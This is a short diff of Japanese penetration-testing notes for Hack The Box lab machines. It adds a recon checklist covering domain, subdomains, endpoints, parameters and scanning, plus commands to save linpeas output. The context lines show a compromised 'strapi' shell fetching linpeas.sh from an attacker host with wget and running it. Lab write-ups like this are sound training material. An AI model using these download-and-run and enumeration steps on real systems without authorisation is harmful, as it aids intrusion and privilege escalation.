@@ -2,7 +2,26 @@
 
 イントロのマシン
 
+　Step0：
 
+　　ターゲットドメインの確定->paper.htb
+
+　Step1：
+
+　　サブドメインの列挙 -> office.paper, chat.office.paper
+　　
+　Step2：
+
+　　エンドポイントの抽出
+
+　Step3：
+
+　　パラメータの抽出
+
+　Step4：
+
+　　スキャンの開始
+　　
 ## port scan
 
 #ポート80 は #httpd 
@@ -212,6 +231,12 @@ strapi@horizontall:/tmp$ wget http://10.10.14.3:8000/linpeas.sh
 strapi@horizontall:/tmp$ chmod +x linpeas.sh
 strapi@horizontall:/tmp$ ./linpeas.sh
 
+```
+
+```
+# Output to file
+./linpeas.sh -a > /dev/shm/linpeas.txt #Victim
+less -r /dev/shm/linpeas.txt #Read with colors
 ```
 
 ### WinPEAS
